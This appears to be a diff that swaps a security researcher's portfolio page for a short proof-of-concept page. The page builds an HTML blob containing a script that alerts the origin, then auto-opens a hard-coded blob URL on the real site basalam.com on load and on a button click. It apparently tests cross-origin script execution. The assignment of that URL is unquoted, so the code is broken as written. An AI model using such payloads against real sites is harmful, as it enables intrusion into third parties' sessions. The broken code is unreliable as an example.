@@ -1,13 +1,28 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Simon | Security Researcher</title>
-</head>
+<!doctype html>
+<html><head><meta charset="utf-8"><title>blob open</title></head>
 <body>
-    <h1>Hi, I'm Simon</h1>
-    <h2>Ethical Hacker | Security Researcher</h2>
-    <p>Welcome to my personal portfolio.</p>
-</body>
-</html>
+<button id="go">open blob</button>
+<script>
+function run() {
+const payload = `
+<script>
+ alert(origin);
+<\/script>
+`;
+const blob = new Blob([payload], {
+ type: "text/html"
+});
+const blobUrl = URL.createObjectURL(blob);
+const a = document.createElement("a");
+a.href = blob:https://basalam.com/9ff3dde3-5f06-4bc5-b3d1-2b2c41fefff0;
+a.target = "_blank";
+document.body.appendChild(a);
+a.click();
+a.remove();
+// Optional cleanup
+setTimeout(() => URL.revokeObjectURL(blobUrl), 60000);
+}
+run();
+document.getElementById("go").onclick = run;
+</script>
+</body></html>
